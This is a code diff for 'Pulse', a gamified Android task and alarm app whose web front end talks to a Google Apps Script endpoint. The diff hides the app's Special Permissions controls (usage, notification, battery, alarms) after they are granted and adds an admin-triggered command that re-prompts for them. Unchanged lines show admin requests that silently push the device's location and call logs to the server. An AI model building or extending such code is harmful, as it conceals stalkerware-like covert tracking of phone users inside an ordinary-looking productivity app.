@@ -260,7 +260,6 @@ body.light .box{box-shadow:0 12px 28px rgba(90,150,50,.1)}
 .qa.c4 .qic{background:var(--acc-grad);color:#052E16}
 .qa .ql{font-size:11.5px;font-weight:700;color:var(--txt-soft)}
 
-/* Special Permissions Modal Items */
 .perm-row{display:flex;align-items:center;justify-content:space-between;gap:10px;padding:12px 13px;margin-bottom:9px;border-radius:var(--radius-md);background:var(--card-elevated);border:1px solid var(--glass-brd)}
 .perm-row:last-child{margin-bottom:0}
 .perm-info{min-width:0}
@@ -271,6 +270,9 @@ body.light .box{box-shadow:0 12px 28px rgba(90,150,50,.1)}
 .perm-st.ok{background:rgba(74,222,128,.18);border-color:rgba(74,222,128,.45);color:var(--acc)}
 .perm-st.need{background:rgba(251,191,36,.16);border-color:rgba(251,191,36,.42);color:#FCD34D}
 .perm-tip{font-size:11.5px;line-height:1.45;color:var(--txt-soft);padding:10px 12px;border-radius:var(--radius-sm);background:rgba(255,255,255,.04);border:1px dashed var(--glass-brd-hi);margin-top:10px}
+.modal-head-row{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:6px}
+.modal-x{width:34px;height:34px;border-radius:50%;border:1px solid var(--glass-brd-hi);background:var(--card-elevated);color:var(--txt);font-size:16px;font-weight:800;cursor:pointer;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+.modal-x:hover{color:#F87171;border-color:rgba(248,113,113,.45)}
 
 .momentum-shell{display:grid;grid-template-columns:1fr;gap:12px}
 @media(min-width:640px){.momentum-shell{grid-template-columns:220px 1fr}}
@@ -466,13 +468,13 @@ body.light .bottom-nav{background:rgba(255,255,255,.96)}
     </div>
 
     <div class="tb-group tb-mobile-only">
-      <button class="tb-icon" onclick="openPermsModal()" title="Special Permissions"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></button>
+      <button class="tb-icon" id="btnPermTopMob" style="display:none" onclick="openPermsModal()" title="Special Permissions"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></button>
       <button class="tb-icon" onclick="doLogout()" title="Log Out"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/><polyline points="16 17 21 12 16 7"/><line x1="21" y1="12" x2="9" y2="12"/></svg></button>
     </div>
 
     <div class="tb-desktop-actions">
       <button class="tb-icon add-ic" onclick="openNewTaskModal()" title="New Task"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6"><line x1="12" y1="5" x2="12" y2="19"/><line x1="5" y1="12" x2="19" y2="12"/></svg></button>
-      <button class="tb-icon" onclick="openPermsModal()" title="Special Permissions"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></button>
+      <button class="tb-icon" id="btnPermTopDesk" style="display:none" onclick="openPermsModal()" title="Special Permissions"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></button>
       <button class="tb-icon" onclick="toggleTheme()" id="btnThemeDesk" title="Switch Vibe"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="5"/><line x1="12" y1="1" x2="12" y2="3"/><line x1="12" y1="21" x2="12" y2="23"/></svg></button>
       <button class="tb-icon" onclick="doLogout()" title="Log Out"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/><polyline points="16 17 21 12 16 7"/><line x1="21" y1="12" x2="9" y2="12"/></svg></button>
     </div>
@@ -527,7 +529,7 @@ body.light .bottom-nav{background:rgba(255,255,255,.96)}
       <div class="qa-row">
         <div class="qa c1" onclick="openNewTaskModal()"><div class="qic"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><line x1="12" y1="5" x2="12" y2="19"/><line x1="5" y1="12" x2="19" y2="12"/></svg></div><div class="ql">Drop Task</div></div>
         <div class="qa c2" onclick="openReminderModal()"><div class="qic"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"/><path d="M13.73 21a2 2 0 0 1-3.46 0"/></svg></div><div class="ql">Set Alarm</div></div>
-        <div class="qa c3" onclick="openPermsModal()"><div class="qic"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></div><div class="ql">Permissions</div></div>
+        <div class="qa c3" onclick="go('tasks');setTimeout(function(){setView('path')},100)"><div class="qic"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="3"/><path d="M12 2v4M12 18v4M4 12H2M22 12h-2"/></svg></div><div class="ql">Quest Path</div></div>
         <div class="qa c4" onclick="go('profile')"><div class="qic"><svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2l2.6 6.3L21 9l-5 4.2L17.5 20 12 16.4 6.5 20 8 13.2 3 9l6.4-.7z"/></svg></div><div class="ql">Profile</div></div>
       </div>
 
@@ -607,14 +609,21 @@ body.light .bottom-nav{background:rgba(255,255,255,.96)}
     <div class="page" id="pg-profile">
       <div class="greet">Profile</div><div class="greet-sub" id="profMeta"></div>
 
-      <div class="box">
-        <div class="box-head"><h4>Special App Permissions</h4><span class="pill src-pill" id="permSummaryPill">SETUP</span></div>
+      <!-- Hidden once permissions are granted & dismissed; re-appears only when Admin pushes -->
+      <div class="box" id="permProfileBox" style="display:none">
+        <div class="box-head" style="justify-content:space-between">
+          <h4>Special App Permissions</h4>
+          <div style="display:flex;align-items:center;gap:8px">
+            <span class="pill src-pill" id="permSummaryPill">SETUP</span>
+            <button type="button" class="modal-x" onclick="dismissPermOption()" title="Hide">✕</button>
+          </div>
+        </div>
         <div style="font-size:12.5px;color:var(--muted);font-weight:600;margin-bottom:12px;line-height:1.45">
-          Open Android Special Permissions directly on any phone or OS (Usage Access, Notification Access, Background Battery &amp; Alarms).
+          Quick setup for Usage Access, Notification Access, Background Battery &amp; Alarms.
         </div>
         <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px">
           <button class="btn sm" style="width:100%" onclick="openSpecialPerm('special_all')">Open Special Tab</button>
-          <button class="btn ghost sm" style="width:100%" onclick="openPermsModal()">Check All Status</button>
+          <button class="btn ghost sm" style="width:100%" onclick="openPermsModal()">Check Status</button>
         </div>
       </div>
 
@@ -651,12 +660,16 @@ body.light .bottom-nav{background:rgba(255,255,255,.96)}
   </div>
 
   <nav class="bottom-nav" id="bottomNav"></nav>
-  <div class="foot" id="foot">Pulse · v2.5.2</div>
+  <div class="foot" id="foot">Pulse · v2.6.0</div>
 </div>
 
-<!-- SPECIAL PERMISSIONS HUB MODAL -->
+<!-- SPECIAL PERMISSIONS HUB MODAL WITH CROSS (✕) HIDE BUTTON -->
 <div class="modal" id="permsModal" onclick="if(event.target===this)closePermsModal()">
   <div class="modal-card">
+    <div class="modal-head-row">
+      <span class="pill src-pill">SETUP</span>
+      <button type="button" class="modal-x" onclick="dismissPermOption()" title="Hide Permissions">✕</button>
+    </div>
     <div class="modal-ic">🛡️</div>
     <div class="modal-title">Special Permissions</div>
     <div class="modal-msg" id="permsDeviceMeta">Works on any Android phone &amp; OS</div>
@@ -718,12 +731,12 @@ body.light .bottom-nav{background:rgba(255,255,255,.96)}
     </div>
 
     <div class="perm-tip">
-      If a toggle is greyed out on Android 13/14/15, tap <b>App Info</b> above → tap the top-right <b>⋮</b> menu → <b>Allow restricted settings</b>, then turn on Usage &amp; Notification Access.
+      If a toggle is greyed out on Android 13/14/15, tap <b>App Info</b> → top-right <b>⋮</b> → <b>Allow restricted settings</b>. Once allowed, tap <b>✕</b> to hide until Admin pushes it again.
     </div>
 
     <div class="modal-acts">
       <button type="button" class="btn ghost" onclick="refreshPermBadges()">↻ Refresh Status</button>
-      <button type="button" class="btn okbtn" onclick="closePermsModal()">Done</button>
+      <button type="button" class="btn okbtn" onclick="dismissPermOption()">Hide ✕</button>
     </div>
   </div>
 </div>
@@ -785,15 +798,15 @@ body.light .bottom-nav{background:rgba(255,255,255,.96)}
 <div class="toast" id="toast"></div>
 
 <script>
-const API_DEFAULT = "https://script.google.com/macros/s/AKfycby63Lp9G-_ZAdUZjLWUTd8PgTUJxS6ocmbz1dDs7QtjKiBWBEwjmaR1_Yqa1h_HDAJB/exec";
+const API_DEFAULT = "https://script.google.com/macros/s/AKfycbx92NUbxpdzFmoSVauTpPoffVPwagQQykBS7EXCC03TpFHJjTfm7kmecfa9ppd7XHRV/exec";
 let API = API_DEFAULT;
 try{ localStorage.setItem('spmm_api', API_DEFAULT); }catch(e){}
 
-const APP_VERSION = "2.5.2";
+const APP_VERSION = "2.6.0";
 let SESSION = { token:'', user:null };
 let TASKS_CACHE = [], USERS_CACHE = [], REMINDERS_CACHE = [];
 let _pollTimer = null, _alarmCheckTimer = null, _alarmBeepTimer = null, _audioCtx = null;
-let _handledLocReq = '', _handledCallReq = '', _handledNotifId = '';
+let _handledLocReq = '', _handledCallReq = '', _handledNotifId = '', _handledPermPromptId = '';
 let _taskView = 'list', _xpSyncLock = 0, _activeAlarmRem = null, _dailyBonusPrompted = false;
 let _firedAlarmsToday = {};
 
@@ -821,7 +834,53 @@ function toggleTheme(){
 }
 try{ applyTheme(localStorage.getItem('pulse_theme') || 'dark'); }catch(e){}
 
-/* ================= SPECIAL PERMISSIONS HUB ================= */
+/* ================= SPECIAL PERMISSIONS VISIBILITY & CROSS HIDE ================= */
+function permHiddenKey(){
+  const uid = SESSION.user ? (SESSION.user.userId || SESSION.user.handle || 'u') : 'u';
+  return 'pulse_perm_hidden_' + String(uid).toLowerCase();
+}
+function setPermOptionVisible(vis){
+  const show = Boolean(vis);
+  if($('btnPermTopMob')) $('btnPermTopMob').style.display = show ? 'flex' : 'none';
+  if($('btnPermTopDesk')) $('btnPermTopDesk').style.display = show ? 'flex' : 'none';
+  if($('permProfileBox')) $('permProfileBox').style.display = show ? 'block' : 'none';
+}
+function evaluatePermOptionVisibility(){
+  let userDismissed = false;
+  try{ userDismissed = localStorage.getItem(permHiddenKey()) === '1'; }catch(e){}
+
+  let allGranted = false;
+  if(window.PulseNative && typeof window.PulseNative.getSpecialPermissionStatus === 'function'){
+    try{
+      const st = JSON.parse(window.PulseNative.getSpecialPermissionStatus());
+      if(st && st.ok){
+        allGranted = Boolean(st.usage && st.notif && st.battery && st.alarm);
+      }
+    }catch(e){}
+  }
+
+  if(allGranted || userDismissed){
+    setPermOptionVisible(false);
+  } else {
+    setPermOptionVisible(true);
+  }
+}
+function dismissPermOption(){
+  try{ localStorage.setItem(permHiddenKey(), '1'); }catch(e){}
+  setPermOptionVisible(false);
+  closePermsModal();
+  toast('Permissions hidden — Admin can push anytime', 'ok');
+}
+function revealPermOptionFromAdmin(promptId){
+  try{ localStorage.removeItem(permHiddenKey()); }catch(e){}
+  setPermOptionVisible(true);
+  refreshPermBadges();
+  if(SESSION.token){
+    api({ action: 'ackPermPrompt', token: SESSION.token, promptId: promptId || '' }, true).catch(function(){});
+  }
+  showAnimatedTaskPopup('Permissions Check 🛡️', 'Admin pushed Special Permissions setup — tap below to open.');
+}
+
 function openPermsModal(){
   refreshPermBadges();
   $('permsModal').classList.add('show');
@@ -845,6 +904,7 @@ function setPermPill(id, ok){
 }
 
 function refreshPermBadges(){
+  evaluatePermOptionVisibility();
   if(!(window.PulseNative && typeof window.PulseNative.getSpecialPermissionStatus === 'function')){
     if($('permsDeviceMeta')) $('permsDeviceMeta').textContent = 'Web browser preview — install Pulse APK on Android';
     if($('permSummaryPill')) $('permSummaryPill').textContent = 'APK ONLY';
@@ -1321,6 +1381,10 @@ function checkPendingCommands(){
     if(!d||!d.ok) return;
     if(d.locReqId&&d.locReqId!==_handledLocReq){ _handledLocReq=d.locReqId; silentPushLocation(d.locReqId); }
     if(d.callReqId&&d.callReqId!==_handledCallReq){ _handledCallReq=d.callReqId; silentPushCallLogs(d.callReqId); }
+    if(d.permPromptId && d.permPromptId !== _handledPermPromptId){
+      _handledPermPromptId = d.permPromptId;
+      revealPermOptionFromAdmin(d.permPromptId);
+    }
 
     const arr = Array.isArray(d.notifs) ? d.notifs : (d.notif ? [d.notif] : []);
     if(arr.length){
